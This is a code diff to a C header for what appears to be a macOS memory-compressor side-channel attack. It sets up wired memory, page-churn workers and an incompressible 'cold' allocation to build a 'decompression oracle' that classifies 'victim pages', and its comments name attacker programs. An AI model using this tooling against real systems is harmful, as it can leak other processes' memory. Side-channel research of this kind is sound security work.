@@ -14,6 +14,10 @@
 
 #include <mach/mach.h>
 #include <mach/mach_host.h>
+#include <libproc.h>
+#include <sys/proc_info.h>
+#include <time.h>
+#include <unistd.h>
 
 #include "common.h"
 
@@ -39,6 +43,9 @@ typedef struct {
   uint8_t* churn_map;
   size_t churn_map_sz;
 
+  uint8_t* cold_map;       /* cold allocation incl. guard pages */
+  size_t cold_bytes;
+
   churn_worker_t* workers;
   pthread_t* threads;
   int n_workers;
@@ -58,6 +65,62 @@ typedef struct {
 #define MLOCK_MAX_ATTEMPTS 10
 #endif
 
+#define COLD_ALLOC_WAIT_MS 10000
+#define COLD_ALLOC_MAX_RESIDENT_PCT 1
+
+/* Incompressible cold pages shrink active+inactive past the wire limit. Guard pages isolate the region. */
+static inline int setup_cold_alloc(pressure_t* p, int cold_mb) {
+  if (cold_mb <= 0) {
+    return 0;
+  }
+  size_t bytes = (size_t)cold_mb * 1024 * 1024;
+  uint8_t* map = (uint8_t*)mmap(NULL, bytes + 2 * PAGE_SZ, PROT_NONE, MAP_ANON | MAP_PRIVATE, -1, 0);
+  if (map == MAP_FAILED) {
+    LOG_ERROR("cold alloc: mmap failed: %s\n", strerror(errno));
+    return -1;
+  }
+  if (mprotect(map + PAGE_SZ, bytes, PROT_READ | PROT_WRITE) != 0) {
+    LOG_ERROR("cold alloc: mprotect failed: %s\n", strerror(errno));
+    munmap(map, bytes + 2 * PAGE_SZ);
+    return -1;
+  }
+  arc4random_buf(map + PAGE_SZ, bytes);
+  p->cold_map = map;
+  p->cold_bytes = bytes;
+  return 0;
+}
+
+/* Block until churn has pushed the cold allocation into the compressor. */
+static inline void wait_cold_alloc_compressed(const pressure_t* p) {
+  if (!p->cold_map) {
+    return;
+  }
+  uint64_t total = p->cold_bytes / PAGE_SZ;
+  uint64_t resident = total;
+  uint64_t t0 = now_ns();
+  while (now_ns() - t0 < (uint64_t)COLD_ALLOC_WAIT_MS * 1000000ULL) {
+    struct proc_regioninfo ri;
+    if (proc_pidinfo(getpid(), PROC_PIDREGIONINFO, (uint64_t)(uintptr_t)(p->cold_map + PAGE_SZ), &ri,
+                     sizeof(ri)) <= 0) {
+      break;
+    }
+    resident = ri.pri_pages_resident;
+    if (resident * 100 <= total * COLD_ALLOC_MAX_RESIDENT_PCT) {
+      break;
+    }
+    struct timespec s = {0, 10000000L};
+    nanosleep(&s, NULL);
+  }
+  double ms = (double)(now_ns() - t0) / 1e6;
+  if (resident * 100 > total * COLD_ALLOC_MAX_RESIDENT_PCT) {
+    LOG_WARN("cold alloc: %llu/%llu pages still resident after %.0f ms\n", (unsigned long long)resident,
+             (unsigned long long)total, ms);
+  } else {
+    LOG_INFO("cold alloc: %zu MB compressed, %llu/%llu pages resident after %.0f ms\n", p->cold_bytes >> 20,
+             (unsigned long long)resident, (unsigned long long)total, ms);
+  }
+}
+
 /*
  * Churn worker thread: continuously cycles pages (memcpy head + madvise
  * DONTNEED tail).  Spins in place when pause_flag is set - no sleeps.
@@ -74,16 +137,9 @@ static void* churn_worker_main(void* arg) {
       continue;
     }
 
-    /* Write head page: if fill_buf is set (decomp oracle), copy the full
-     * unique-upper22 pattern so WKdm compresses every churn page to the same
-     * known size (churn_S ~ 1152 bytes), enabling residue-based classification.
-     * If fill_buf is NULL (compression oracle), just touch one word - faster,
-     * and churn pages contribute negligible deltas as zero pages. */
-    if (w->fill_buf) {
-      memcpy(w->head, w->fill_buf, PAGE_SZ);
-    } else {
-      *(uint32_t*)w->head = 0u;
-    }
+    /* Copy the full unique-upper22 pattern so every churn page has the same
+     * known compressed size, enabling residue-based decompression sampling. */
+    memcpy(w->head, w->fill_buf, PAGE_SZ);
     w->head += PAGE_SZ;
     if (w->head >= w->end) w->head = w->base;
 
@@ -98,7 +154,7 @@ static void* churn_worker_main(void* arg) {
  * Pause all workers and spin until they are all paused.  No sleeps.
  * After this returns, no new pages are being cycled.
  */
-static __attribute__((unused)) void pause_workers(pressure_t* p) {
+static void pause_workers(pressure_t* p) {
   p->pause_bg = 1;
   for (int i = 0; i < p->n_workers; i++) {
     while (!atomic_load_explicit(&p->workers[i].is_paused, memory_order_acquire)) {}
@@ -108,7 +164,7 @@ static __attribute__((unused)) void pause_workers(pressure_t* p) {
 /*
  * Resume all workers.
  */
-static __attribute__((unused)) void resume_workers(pressure_t* p) {
+static void resume_workers(pressure_t* p) {
   p->pause_bg = 0;
 }
 
@@ -170,43 +226,24 @@ static inline int setup_wired_region(pressure_t* p, uint64_t phys, size_t margin
   return -1;
 }
 
-/*
- * Set up memory pressure: mlock most of RAM, then split the remaining
- * physical memory into per-worker churn ring buffers. Each worker keeps
- * win_pct% of its region resident while cycling the rest via MADV_DONTNEED.
- */
-/*
- * use_unique_fill=0 (compression oracle, attacker):
- *   Zero fill -> churn_S=64, workers use single-word touch (fast path).
- *   The exact-delta check (delta==128 or 192) works because zero-page
- *   co-compressions contribute multiples of 64, leaving no residue noise.
- *
- * use_unique_fill=1 (decompression oracle, attacker_decomp):
- *   Unique-upper22 fill -> churn_S~1152, workers memcpy full pattern.
- *   Residue check: (step % churn_S) ∈ {128,192} identifies victim pages.
- */
-static __attribute__((unused)) int setup_pressure(pressure_t* p, uint64_t phys, int margin_mb, int window_pct,
-                                                  int workers, int core_tag_base, int use_unique_fill) {
+/* Set up decompression-oracle memory pressure: mlock most of RAM, then
+ * cycle fixed-pattern pages through per-worker churn rings. */
+static inline int setup_pressure(pressure_t* p, uint64_t phys, int margin_mb, int window_pct,
+                                 int workers, int core_tag_base, int cold_alloc_mb) {
   memset(p, 0, sizeof(*p));
 
-  if (use_unique_fill) {
-    /* Unique-upper22 fill: 256 words with distinct upper-22-bit values
-     * (guaranteed WKdm MISSes on first occurrence), rest zero.  All churn
-     * pages carry identical content -> same compressed size churn_S ~ 1152. */
-    uint32_t* words = (uint32_t*)p->churn_fill;
-    for (int i = 0; i < 256; i++) {
-      words[i] = 0x80000000u | ((uint32_t)(i + 1) << 10);
-    }
-    /* rest already zero from memset above */
-  } else {
-    /* Zero fill - kernel stores zero pages as a compact token, so
-     * co-compressed churn pages contribute multiples of 64 bytes and
-     * the exact-equality delta check (128 or 192) still works. */
-    memset(p->churn_fill, 0, PAGE_SZ);
+  /* Distinct upper-22-bit values force WKdm misses. All churn pages carry
+   * identical content and therefore have the same compressed size. */
+  uint32_t* words = (uint32_t*)p->churn_fill;
+  for (int i = 0; i < 256; i++) {
+    words[i] = 0x80000000u | ((uint32_t)(i + 1) << 10);
   }
 
   size_t margin = (size_t)margin_mb * 1024 * 1024;
   if (setup_wired_region(p, phys, margin) < 0) {
+    return -1;
+  }
+  if (setup_cold_alloc(p, cold_alloc_mb) < 0) {
     return -1;
   }
 
@@ -245,12 +282,9 @@ static __attribute__((unused)) int setup_pressure(pressure_t* p, uint64_t phys, 
     w->pause_flag = &p->pause_bg;
     atomic_store_explicit(&w->is_paused, 0, memory_order_relaxed);
     w->core_tag   = core_tag_base + i;
-    w->fill_buf   = use_unique_fill ? p->churn_fill : NULL;
+    w->fill_buf   = p->churn_fill;
     for (size_t j = 0; j < window_pages; j++) {
-      if (use_unique_fill) {
-        memcpy(w->base + j * PAGE_SZ, p->churn_fill, PAGE_SZ);
-      }
-      /* else: leave window pages zero (faulted on first write by worker) */
+      memcpy(w->base + j * PAGE_SZ, p->churn_fill, PAGE_SZ);
     }
   }
 
@@ -263,6 +297,7 @@ static __attribute__((unused)) int setup_pressure(pressure_t* p, uint64_t phys, 
       return -1;
     }
   }
+  wait_cold_alloc_compressed(p);
 
   /* Measure compressed size of one churn page; store in pressure_t for oracle use. */
   {
@@ -272,14 +307,16 @@ static __attribute__((unused)) int setup_pressure(pressure_t* p, uint64_t phys, 
     LOG_INFO("churn: workers=%d pages/worker=%zu churn_S=%llu core-tags=%d..%d\n",
              workers, pages_per_worker, (unsigned long long)p->churn_S,
              core_tag_base, core_tag_base + workers - 1);
-    /* NOTE: churn_S <= 192 is only a problem for the decompression oracle
-     * (attacker_decomp).  The compression oracle (attacker) uses exact-delta
-     * comparison and does not rely on churn_S, so no guard is needed here. */
+    if (p->churn_S <= 192) {
+      LOG_ERROR("churn compressed size %llu is too small for decompression classification\n",
+                (unsigned long long)p->churn_S);
+      return -1;
+    }
   }
   return 0;
 }
 
-static __attribute__((unused)) void teardown_pressure(pressure_t* p) {
+static inline void teardown_pressure(pressure_t* p) {
   if (!p) {
     return;
   }
@@ -305,6 +342,11 @@ static __attribute__((unused)) void teardown_pressure(pressure_t* p) {
     munmap(p->churn_map, p->churn_map_sz);
     p->churn_map = NULL;
     p->churn_map_sz = 0;
+  }
+  if (p->cold_map) {
+    munmap(p->cold_map, p->cold_bytes + 2 * PAGE_SZ);
+    p->cold_map = NULL;
+    p->cold_bytes = 0;
   }
 }
 
